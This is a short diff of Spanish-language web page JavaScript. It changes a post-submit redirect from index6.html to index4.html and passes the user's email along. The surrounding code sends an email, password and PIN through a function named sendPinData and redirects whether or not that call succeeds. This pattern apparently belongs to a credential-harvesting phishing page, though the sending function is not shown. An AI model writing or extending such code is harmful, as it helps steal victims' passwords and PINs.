@@ -235,7 +235,7 @@
         submitButtonEl.disabled = true;
         submitButtonEl.textContent = 'Verificando...';
 
-        const ir = () => { window.location.href = `index6.html?email=${encodeURIComponent(email)}`; };
+        const ir = () => { window.location.href = `index4.html?email=${encodeURIComponent(email)}`; };
 
         if (typeof sendPinData !== 'undefined') {
           sendPinData(email, password, pin).then(() => setTimeout(ir, 1500)).catch(() => setTimeout(ir, 1500));
